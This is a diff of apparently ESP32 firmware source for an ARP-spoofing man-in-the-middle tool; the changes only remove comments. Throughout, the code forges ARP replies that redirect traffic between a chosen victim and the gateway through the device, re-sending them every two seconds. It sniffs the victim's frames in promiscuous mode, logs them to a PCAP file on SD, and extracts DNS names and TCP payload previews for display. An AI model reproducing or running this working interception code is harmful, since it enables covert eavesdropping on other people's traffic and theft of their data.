@@ -8,14 +8,14 @@
 #include "esp_wifi.h"
 #include "esp_private/wifi.h"
 
-// ─── PCAP Constants ──────────────────────────────────────────────────────────
+
 #define MITM_PCAP_MAGIC      0xa1b2c3d4
 #define MITM_PCAP_VER_MAJ    2
 #define MITM_PCAP_VER_MIN    4
 #define MITM_PCAP_SNAPLEN    65535
-#define MITM_PCAP_LINKTYPE   1    // DLT_EN10MB (Ethernet)
+#define MITM_PCAP_LINKTYPE   1    
 
-// ─── ARP Frame Constants ──────────────────────────────────────────────────────
+
 #define ETH_HDR_LEN      14
 #define ARP_HDR_LEN      28
 #define FRAME_LEN        42
@@ -24,7 +24,7 @@
 #define ARP_PROTO_IP     0x0800
 #define ETH_PROTO_ARP    0x0806
 
-// ─── Ring Buffer for PCAP ─────────────────────────────────────────────────────
+
 #define MITM_RING_COUNT  8
 #define MITM_RING_MAXPKT 1500
 
@@ -39,7 +39,7 @@ static MitmRingEntry      mitm_ring[MITM_RING_COUNT];
 static volatile int       mitm_ring_head = 0;
 static volatile int       mitm_ring_tail = 0;
 
-// ─── State ────────────────────────────────────────────────────────────────────
+
 static bool           mitm_active       = false;
 static ArpMitmConfig  mitm_cfg;
 static ArpMitmStats   mitm_stats;
@@ -49,7 +49,7 @@ static uint32_t       mitm_start_ms     = 0;
 static uint32_t       mitm_last_arp_ms  = 0;
 #define MITM_ARP_INTERVAL_MS  2000
 
-// ─── PCAP Header Write ────────────────────────────────────────────────────────
+
 static void write_pcap_global_header(File& f) {
     uint32_t magic    = MITM_PCAP_MAGIC;
     uint16_t vmaj     = MITM_PCAP_VER_MAJ;
@@ -68,31 +68,30 @@ static void write_pcap_global_header(File& f) {
     f.write((uint8_t*)&linktype, 4);
 }
 
-// ─── Build ARP Reply Frame ────────────────────────────────────────────────────
-// Tells dest_mac that src_ip is at src_mac
+
 static void build_arp_reply(uint8_t* frame,
                              const uint8_t* src_mac, const uint8_t* src_ip,
                              const uint8_t* dst_mac, const uint8_t* dst_ip) {
-    // Ethernet header
-    memcpy(frame,     dst_mac, 6);  // dst
-    memcpy(frame + 6, src_mac, 6);  // src
+    
+    memcpy(frame,     dst_mac, 6);  
+    memcpy(frame + 6, src_mac, 6);  
     frame[12] = (ETH_PROTO_ARP >> 8) & 0xFF;
     frame[13] = ETH_PROTO_ARP & 0xFF;
 
-    // ARP payload
+    
     uint8_t* arp = frame + ETH_HDR_LEN;
     uint16_t hw  = htons(ARP_HW_TYPE);
     uint16_t pt  = htons(ARP_PROTO_IP);
     uint16_t op  = htons(ARP_REPLY_OP);
-    memcpy(arp,      &hw, 2);   // hw type
-    memcpy(arp + 2,  &pt, 2);   // proto type
-    arp[4] = 6;                  // hw len
-    arp[5] = 4;                  // proto len
-    memcpy(arp + 6,  &op, 2);   // opcode reply
-    memcpy(arp + 8,  src_mac, 6); // sender MAC
-    memcpy(arp + 14, src_ip,  4); // sender IP
-    memcpy(arp + 18, dst_mac, 6); // target MAC
-    memcpy(arp + 24, dst_ip,  4); // target IP
+    memcpy(arp,      &hw, 2);   
+    memcpy(arp + 2,  &pt, 2);   
+    arp[4] = 6;                  
+    arp[5] = 4;                  
+    memcpy(arp + 6,  &op, 2);   
+    memcpy(arp + 8,  src_mac, 6); 
+    memcpy(arp + 14, src_ip,  4); 
+    memcpy(arp + 18, dst_mac, 6); 
+    memcpy(arp + 24, dst_ip,  4); 
 }
 
 static void detect_protocol(const uint8_t* pkt, uint16_t len,
@@ -101,9 +100,9 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
     summary_out[0] = '\0';
     if (len < 14) return;
 
-    // Get Ethernet MAC addresses
-    const uint8_t* a1 = pkt;       // destination MAC
-    const uint8_t* a2 = pkt + 6;   // source MAC
+    
+    const uint8_t* a1 = pkt;       
+    const uint8_t* a2 = pkt + 6;   
 
     bool is_to_gw = (memcmp(a1, mitm_cfg.gateway_mac, 6) == 0);
     bool is_from_vic = (memcmp(a2, mitm_cfg.victim_mac, 6) == 0);
@@ -127,11 +126,11 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
         strncpy(proto_out, "DATA", 31);
     }
 
-    // Ethernet frame structure
+    
     uint16_t eth_type = ((uint16_t)pkt[12] << 8) | pkt[13];
     int ip_offset = ETH_HDR_LEN;
 
-    if (eth_type == 0x0806) { // ARP
+    if (eth_type == 0x0806) { 
         strncpy(proto_out, "ARP", 31);
         if (len >= ip_offset + 28) {
             const uint8_t* arp = pkt + ip_offset;
@@ -143,13 +142,13 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
             }
         }
         return;
-    } else if (eth_type == 0x86DD) { // IPv6
+    } else if (eth_type == 0x86DD) { 
         strncpy(proto_out, "IPv6", 31);
         snprintf(summary_out, 63, "IPv6 Packet [%u B]", len);
         return;
     }
 
-    if (eth_type != 0x0800) return; // Only IPv4 past here
+    if (eth_type != 0x0800) return; 
     if (len < ip_offset + 20) return;
 
     const uint8_t* ip = pkt + ip_offset;
@@ -159,7 +158,7 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
     int payload_len = len - ip_offset - ip_header_len;
     if (payload_len < 0) return;
 
-    if (proto == 17) { // UDP
+    if (proto == 17) { 
         if (payload_len < 8) return;
         uint16_t dst_port = ((uint16_t)payload[2] << 8) | payload[3];
         uint16_t src_port = ((uint16_t)payload[0] << 8) | payload[1];
@@ -168,7 +167,7 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
             const uint8_t* udp_payload = payload + 8;
             int udp_payload_len = payload_len - 8;
             if (udp_payload_len > 12) {
-                // Extract first query name roughly
+                
                 const uint8_t* qname = udp_payload + 12;
                 char name[48] = "";
                 int ni = 0;
@@ -187,7 +186,7 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
             snprintf(proto_out, 31, "UDP");
             snprintf(summary_out, 63, "UDP: %d -> %d [%d B]", src_port, dst_port, payload_len);
         }
-    } else if (proto == 6) { // TCP
+    } else if (proto == 6) { 
         if (payload_len < 20) return;
         uint16_t dst_port = ((uint16_t)payload[2] << 8) | payload[3];
         uint16_t src_port = ((uint16_t)payload[0] << 8) | payload[1];
@@ -209,7 +208,7 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
                 int copy_len = tcp_plen < 40 ? tcp_plen : 40;
                 memcpy(preview, tcp_payload, copy_len);
                 preview[copy_len] = '\0';
-                // Replace non-printable
+                
                 for (int i = 0; i < copy_len; i++) {
                     if (preview[i] < 32 || preview[i] > 126) preview[i] = '.';
                 }
@@ -221,13 +220,13 @@ static void detect_protocol(const uint8_t* pkt, uint16_t len,
             snprintf(proto_out, 31, "TCP");
             snprintf(summary_out, 63, "TCP: %d -> %d [%d B]", src_port, dst_port, payload_len);
         }
-    } else if (proto == 1) { // ICMP
+    } else if (proto == 1) { 
         strncpy(proto_out, "ICMP", 31);
         snprintf(summary_out, 63, "ICMP Packet [%d B]", payload_len);
     }
 }
 
-// ─── Promiscuous Callback ────────────────────────────────────────────────────
+
 static volatile uint32_t mitm_pkt_seen = 0;
 
 static void IRAM_ATTR mitm_promisc_cb(void* buf, wifi_promiscuous_pkt_type_t type) {
@@ -266,7 +265,7 @@ static void IRAM_ATTR mitm_promisc_cb(void* buf, wifi_promiscuous_pkt_type_t typ
         src_mac = (pkt_len >= 30) ? (payload + 24) : a2;
     }
 
-    // Match checking against configured victim/gateway MACs
+    
     bool match =
         memcmp(src_mac, mitm_cfg.victim_mac,  6) == 0 ||
         memcmp(dst_mac, mitm_cfg.victim_mac,  6) == 0 ||
@@ -275,30 +274,30 @@ static void IRAM_ATTR mitm_promisc_cb(void* buf, wifi_promiscuous_pkt_type_t typ
 
     if (!match) return;
 
-    // Parse subtype to determine exact 802.11 header length dynamically
+    
     uint8_t fc_subtype = (payload[0] >> 4) & 0x0F;
     
-    // Ignore subtypes that do not carry data
+    
     if ((fc_subtype >= 4 && fc_subtype <= 7) || fc_subtype >= 12) return;
 
-    int mac_header_len = 24; // Base header
+    int mac_header_len = 24; 
     if (to_ds && from_ds) {
-        mac_header_len += 6; // Addr4
+        mac_header_len += 6; 
     }
     if ((fc_subtype & 0x08) != 0) {
-        mac_header_len += 2; // QoS Control
+        mac_header_len += 2; 
     }
     if (fc_flags & 0x80) {
-        mac_header_len += 4; // HT Control
+        mac_header_len += 4; 
     }
 
     bool protected_frame = fc_flags & 0x40;
     int llc_offset = mac_header_len + (protected_frame ? 8 : 0);
-    uint16_t eth_type = 0; // Initialize as unrecognized
+    uint16_t eth_type = 0; 
     int ip_payload_offset = 0;
 
     if (pkt_len >= llc_offset + 8) {
-        // Check for LLC SNAP header (0xAA 0xAA 0x03 0x00 0x00 0x00)
+        
         if (payload[llc_offset] == 0xAA && 
             payload[llc_offset + 1] == 0xAA &&
             payload[llc_offset + 2] == 0x03 &&
@@ -311,32 +310,32 @@ static void IRAM_ATTR mitm_promisc_cb(void* buf, wifi_promiscuous_pkt_type_t typ
         }
     }
 
-    // If it's not a recognized decrypted packet type, discard it to avoid corrupted/encrypted garbage
+    
     if (eth_type == 0) return;
 
     int ip_len = pkt_len - ip_payload_offset;
     if (ip_len <= 0 || ip_len > (MITM_RING_MAXPKT - 14)) return;
 
-    // Dynamic trimming to avoid copying MIC or FCS
-    if (eth_type == 0x0800 && ip_len >= 20) { // IPv4
+    
+    if (eth_type == 0x0800 && ip_len >= 20) { 
         uint16_t ip_total_len = ((uint16_t)payload[ip_payload_offset + 2] << 8) | payload[ip_payload_offset + 3];
         if (ip_total_len >= 20 && ip_total_len <= ip_len) {
             ip_len = ip_total_len;
         }
-    } else if (eth_type == 0x86DD && ip_len >= 40) { // IPv6
+    } else if (eth_type == 0x86DD && ip_len >= 40) { 
         uint16_t ipv6_payload_len = ((uint16_t)payload[ip_payload_offset + 4] << 8) | payload[ip_payload_offset + 5];
         uint32_t ipv6_total_len = 40 + ipv6_payload_len;
         if (ipv6_total_len <= (uint32_t)ip_len) {
             ip_len = ipv6_total_len;
         }
-    } else if (eth_type == 0x0806) { // ARP
+    } else if (eth_type == 0x0806) { 
         if (ip_len >= 28) {
             ip_len = 28;
         }
     }
 
     int next_head = (mitm_ring_head + 1) % MITM_RING_COUNT;
-    if (next_head == mitm_ring_tail) return; // Ring full, drop
+    if (next_head == mitm_ring_tail) return; 
 
     MitmRingEntry& entry = mitm_ring[mitm_ring_head];
     uint32_t now_ms = millis();
@@ -344,19 +343,19 @@ static void IRAM_ATTR mitm_promisc_cb(void* buf, wifi_promiscuous_pkt_type_t typ
     entry.ts_usec = (now_ms % 1000) * 1000;
     entry.len     = 14 + ip_len;
 
-    // Form Ethernet header
+    
     memcpy(entry.data, dst_mac, 6);
     memcpy(entry.data + 6, src_mac, 6);
     entry.data[12] = (eth_type >> 8) & 0xFF;
     entry.data[13] = eth_type & 0xFF;
 
-    // Copy IP/IPv6/ARP payload
+    
     memcpy(entry.data + 14, payload + ip_payload_offset, ip_len);
 
     mitm_ring_head = next_head;
 }
 
-// ─── Public API ──────────────────────────────────────────────────────────────
+
 void arp_mitm_start(const ArpMitmConfig& cfg) {
     if (mitm_active) arp_mitm_stop();
 
@@ -366,7 +365,7 @@ void arp_mitm_start(const ArpMitmConfig& cfg) {
 
     WiFi.macAddress(mitm_src_mac);
 
-    // Open PCAP file on SD
+    
     instance.lockSPI(portMAX_DELAY);
     if (SD.begin()) {
         if (!SD.exists("/arplog")) SD.mkdir("/arplog");
@@ -383,7 +382,7 @@ void arp_mitm_start(const ArpMitmConfig& cfg) {
     mitm_last_arp_ms = 0;
     mitm_active    = true;
 
-    // Enable promiscuous mode
+    
     esp_wifi_set_promiscuous(true);
     wifi_promiscuous_filter_t filter = {.filter_mask = WIFI_PROMIS_FILTER_MASK_ALL};
     esp_wifi_set_promiscuous_filter(&filter);
@@ -423,19 +422,19 @@ void arp_mitm_loop(void) {
 
     uint32_t now = millis();
 
-    // ─── Send ARP Poison Frames ───────────────────────────────────────────
+    
     if (now - mitm_last_arp_ms >= MITM_ARP_INTERVAL_MS) {
         mitm_last_arp_ms = now;
 
         uint8_t frame[FRAME_LEN];
 
-        // Tell victim: gateway IP is at our MAC
+        
         build_arp_reply(frame,
                         mitm_src_mac,       mitm_cfg.gateway_ip,
                         mitm_cfg.victim_mac, mitm_cfg.victim_ip);
         esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
 
-        // Tell gateway: victim IP is at our MAC
+        
         build_arp_reply(frame,
                         mitm_src_mac,        mitm_cfg.victim_ip,
                         mitm_cfg.gateway_mac, mitm_cfg.gateway_ip);
@@ -444,7 +443,7 @@ void arp_mitm_loop(void) {
         mitm_stats.arp_sends++;
     }
 
-    // ─── Drain Ring Buffer → PCAP File ───────────────────────────────────
+    
     int drained = 0;
     if (mitm_ring_tail != mitm_ring_head) {
         instance.lockSPI(portMAX_DELAY);
@@ -465,7 +464,7 @@ void arp_mitm_loop(void) {
             mitm_stats.packets_captured++;
             mitm_stats.bytes_captured += entry.len;
 
-            // Detect protocol for live display
+            
             detect_protocol(entry.data, entry.len,
                             mitm_stats.last_proto,
                             mitm_stats.last_summary);
@@ -474,7 +473,7 @@ void arp_mitm_loop(void) {
         instance.unlockSPI();
     }
 
-    // Periodic file flush every 20 packets
+    
     static uint32_t last_flush_pkt = 0;
     if (mitm_stats.packets_captured - last_flush_pkt >= 20) {
         last_flush_pkt = mitm_stats.packets_captured;
@@ -483,10 +482,10 @@ void arp_mitm_loop(void) {
         instance.unlockSPI();
     }
 
-    // Update elapsed time
+    
     mitm_stats.elapsed_sec = (millis() - mitm_start_ms) / 1000;
 
-    // Debug every 5 seconds
+    
     static uint32_t last_dbg_ms = 0;
     if (millis() - last_dbg_ms >= 5000) {
         last_dbg_ms = millis();
